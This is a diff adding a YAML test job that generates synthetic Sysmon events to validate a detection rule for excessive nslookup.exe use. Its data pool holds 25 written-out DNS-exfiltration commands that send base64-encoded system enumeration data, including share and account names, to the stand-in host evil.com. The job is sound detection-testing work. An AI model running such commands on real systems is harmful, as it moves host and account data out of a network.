@@ -1,0 +1,98 @@
+type: job
+name: Excessive Usage of NSLOOKUP App
+detection:
+  source: escu
+  name: "ESCU - Excessive Usage of NSLOOKUP App - Rule"
+  id: 0a69fdaa-a2b8-11eb-b16d-acde48001122
+description: |
+  Validates detection of a burst of nslookup.exe launches on one host. Sysmon
+  EID 1 (Process Create) records a parent process, for example cmd.exe,
+  starting nslookup.exe more than twenty times within the same minute, each
+  run requesting an A or TXT lookup of a base64-encoded name, with the parent
+  command line requesting that the output be redirected to a temp file in
+  the user's profile.
+
+mitre:
+  tactics: [exfiltration]
+  techniques: [T1048]
+
+state:
+  domain_short:       CORP
+  domain_tld:         local
+  domain_short_lower: fn.lower(ref.domain_short)
+  domain_fqdn:        "${ref.domain_short_lower}.${ref.domain_tld}"
+  computer:           gen.hostname(class=windows-workstation, domain=ref.domain_fqdn)
+  username:           gen.username()
+  user:               "${ref.domain_short}\\${ref.username}"
+  sysmon_pid:         gen.int(min=1000, max=2999)
+  sysmon_tid:         gen.int(min=1000, max=9999)
+  logon_guid_raw:     fn.upper(gen.uuid())
+  logon_id_hex:       gen.hex(len=6)
+  record_base:        gen.int(min=1000, max=9999)
+  parent_pid_base:    gen.int(min=30, max=58)
+  child_pid_base:     gen.int(min=60, max=99)
+
+pools:
+  - id: nslookup-lookups
+    sampling:
+      mode: round_robin
+    csv:
+      data: |
+        record_seq,command_line,parent_args,tmp_file
+        01,"nslookup.exe  -timeout=5 -retry=3 -type=A Kioqd2luMzJfY29tcHV0ZXJzeXN0ZW0qKio= evil.com ",nslookup.exe -timeout=5 -retry=3 -type=A Kioqd2luMzJfY29tcHV0ZXJzeXN0ZW0qKio= evil.com,nlkkjre.tmp
+        02,"nslookup.exe  -timeout=5 -retry=3 -type=A LS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLQ== evil.com ",nslookup.exe -timeout=5 -retry=3 -type=A LS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLQ== evil.com,nlhwdnu.tmp
+        03,"nslookup.exe  -timeout=5 -retry=3 -type=A RG9tYWluTWVtYmVyOiBubw== evil.com ",nslookup.exe -timeout=5 -retry=3 -type=A RG9tYWluTWVtYmVyOiBubw== evil.com,nlxfzsw.tmp
+        04,"nslookup.exe  -timeout=5 -retry=3 -type=TXT KioqV2luMzJfU2hhcmUqKio= evil.com ",nslookup.exe -timeout=5 -retry=3 -type=TXT KioqV2luMzJfU2hhcmUqKio= evil.com,nlqin.tmp
+        05,"nslookup.exe  -timeout=5 -retry=3 -type=TXT U2hhcmVOYW1lOiBBRE1JTiQ= evil.com ",nslookup.exe -timeout=5 -retry=3 -type=TXT U2hhcmVOYW1lOiBBRE1JTiQ= evil.com,nljny.tmp
+        06,"nslookup.exe  -timeout=5 -retry=3 -type=TXT U2hhcmVQYXRoOiBDOlxXaW5kb3dz evil.com ",nslookup.exe -timeout=5 -retry=3 -type=TXT U2hhcmVQYXRoOiBDOlxXaW5kb3dz evil.com,nlxcujr.tmp
+        07,"nslookup.exe  -timeout=5 -retry=3 -type=TXT U2hhcmVEZXNjOiBSZW1vdGUgQWRtaW4= evil.com ",nslookup.exe -timeout=5 -retry=3 -type=TXT U2hhcmVEZXNjOiBSZW1vdGUgQWRtaW4= evil.com,nlvghi.tmp
+        08,"nslookup.exe  -timeout=5 -retry=3 -type=TXT U2hhcmVOYW1lOiBDJA== evil.com ",nslookup.exe -timeout=5 -retry=3 -type=TXT U2hhcmVOYW1lOiBDJA== evil.com,nlfgkmqzn.tmp
+        09,"nslookup.exe  -timeout=5 -retry=3 -type=TXT U2hhcmVQYXRoOiBDOlw= evil.com ",nslookup.exe -timeout=5 -retry=3 -type=TXT U2hhcmVQYXRoOiBDOlw= evil.com,nlsmxwj.tmp
+        10,"nslookup.exe  -timeout=5 -retry=3 -type=TXT U2hhcmVEZXNjOiBEZWZhdWx0IHNoYXJl evil.com ",nslookup.exe -timeout=5 -retry=3 -type=TXT U2hhcmVEZXNjOiBEZWZhdWx0IHNoYXJl evil.com,nlmri.tmp
+        11,"nslookup.exe  -timeout=5 -retry=3 -type=TXT U2hhcmVOYW1lOiBJUEMk evil.com ",nslookup.exe -timeout=5 -retry=3 -type=TXT U2hhcmVOYW1lOiBJUEMk evil.com,nldbxri.tmp
+        12,"nslookup.exe  -timeout=5 -retry=3 -type=TXT U2hhcmVQYXRoOiA= evil.com ",nslookup.exe -timeout=5 -retry=3 -type=TXT U2hhcmVQYXRoOiA= evil.com,nltze.tmp
+        13,"nslookup.exe  -timeout=5 -retry=3 -type=TXT U2hhcmVEZXNjOiBSZW1vdGUgSVBD evil.com ",nslookup.exe -timeout=5 -retry=3 -type=TXT U2hhcmVEZXNjOiBSZW1vdGUgSVBD evil.com,nlhpglh.tmp
+        14,"nslookup.exe  -timeout=5 -retry=3 -type=TXT U2hhcmVOYW1lOiBORVRMT0dPTg== evil.com ",nslookup.exe -timeout=5 -retry=3 -type=TXT U2hhcmVOYW1lOiBORVRMT0dPTg== evil.com,nllhzmpl.tmp
+        15,"nslookup.exe  -timeout=5 -retry=3 -type=TXT U2hhcmVOYW1lOiBTWVNWT0w= evil.com ",nslookup.exe -timeout=5 -retry=3 -type=TXT U2hhcmVOYW1lOiBTWVNWT0w= evil.com,nlquwl.tmp
+        16,"nslookup.exe  -timeout=5 -retry=3 -type=TXT U2hhcmVQYXRoOiBDOlxXaW5kb3dzXFNZU1ZPTFxzeXN2b2w= evil.com ",nslookup.exe -timeout=5 -retry=3 -type=TXT U2hhcmVQYXRoOiBDOlxXaW5kb3dzXFNZU1ZPTFxzeXN2b2w= evil.com,nljrods.tmp
+        17,"nslookup.exe  -timeout=5 -retry=3 -type=TXT U2hhcmVEZXNjOiBMb2dvbiBzZXJ2ZXIgc2hhcmUg evil.com ",nslookup.exe -timeout=5 -retry=3 -type=TXT U2hhcmVEZXNjOiBMb2dvbiBzZXJ2ZXIgc2hhcmUg evil.com,nlccw.tmp
+        18,"nslookup.exe  -timeout=5 -retry=3 -type=TXT KioqV2luMzJfVXNlckFjY291bnQqKio= evil.com ",nslookup.exe -timeout=5 -retry=3 -type=TXT KioqV2luMzJfVXNlckFjY291bnQqKio= evil.com,nlygq.tmp
+        19,"nslookup.exe  -timeout=5 -retry=3 -type=A VXNlckZ1bGxOYW1lOiA= evil.com ",nslookup.exe -timeout=5 -retry=3 -type=A VXNlckZ1bGxOYW1lOiA= evil.com,nlhuris.tmp
+        20,"nslookup.exe  -timeout=5 -retry=3 -type=A QWNjVHlwZTogNTEy evil.com ",nslookup.exe -timeout=5 -retry=3 -type=A QWNjVHlwZTogNTEy evil.com,nlhymy.tmp
+        21,"nslookup.exe  -timeout=5 -retry=3 -type=A VXNlck5hbWU6IEd1ZXN0 evil.com ",nslookup.exe -timeout=5 -retry=3 -type=A VXNlck5hbWU6IEd1ZXN0 evil.com,nlrjswwo.tmp
+        22,"nslookup.exe  -timeout=5 -retry=3 -type=A VXNlck5hbWU6IGtyYnRndA== evil.com ",nslookup.exe -timeout=5 -retry=3 -type=A VXNlck5hbWU6IGtyYnRndA== evil.com,nluho.tmp
+        23,"nslookup.exe  -timeout=5 -retry=3 -type=A VXNlck5hbWU6IERlZmF1bHRBY2NvdW50 evil.com ",nslookup.exe -timeout=5 -retry=3 -type=A VXNlck5hbWU6IERlZmF1bHRBY2NvdW50 evil.com,nlilt.tmp
+        24,"nslookup.exe  -timeout=5 -retry=3 -type=A KioqV2luMzJfTmV0d29ya0FkYXB0ZXJDb25maWd1cmF0aW9uKioq evil.com ",nslookup.exe -timeout=5 -retry=3 -type=A KioqV2luMzJfTmV0d29ya0FkYXB0ZXJDb25maWd1cmF0aW9uKioq evil.com,nllmpt.tmp
+        25,"nslookup.exe  -timeout=5 -retry=3 -type=A U2VydmljZU5hbWU6IGVuYQ== evil.com ",nslookup.exe -timeout=5 -retry=3 -type=A U2VydmljZU5hbWU6IGVuYQ== evil.com,nlhskaa.tmp
+
+workloads:
+  - scenario: scenarios/windows/sysmon/process-create/dns-exfiltration-nslookup
+    loop: 25
+    bindings:
+      domain_short:        ref.domain_short
+      domain_tld:          ref.domain_tld
+      computer:            ref.computer
+      username:            ref.username
+      user:                ref.user
+      sysmon_pid:          ref.sysmon_pid
+      sysmon_tid:          ref.sysmon_tid
+      logon_guid_raw:      ref.logon_guid_raw
+      logon_id_hex:        ref.logon_id_hex
+      process_guid_raw:    fn.upper(gen.uuid())
+      parent_guid_raw:     fn.upper(gen.uuid())
+      lookup:              pool.nslookup-lookups
+      child_pid_str:       "${ref.child_pid_base}${ref.lookup.record_seq}"
+      parent_pid_str:      "${ref.parent_pid_base}${ref.lookup.record_seq}"
+      process_id:          gen.int(min=ref.child_pid_str, max=ref.child_pid_str)
+      parent_process_id:   gen.int(min=ref.parent_pid_str, max=ref.parent_pid_str)
+      record_id:           "${ref.record_base}${ref.lookup.record_seq}"
+      # Interpolation yields a string; min=max turns it into the integer EventRecordID needs.
+      event_record_id:     gen.int(min=ref.record_id, max=ref.record_id)
+      command_line:        ref.lookup.command_line
+      parent_command_line: '"C:\Windows\system32\cmd.exe" /c ${ref.lookup.parent_args} > C:\Users\${ref.username}\AppData\Local\Temp\2\${ref.lookup.tmp_file} 2>&1'
+    expectation:
+      expected: alert
+      summary: "cmd.exe starts nslookup.exe 25 times on one host within the same minute"
+      mitre:
+        tactics: [exfiltration]
+        techniques: [T1048.003]
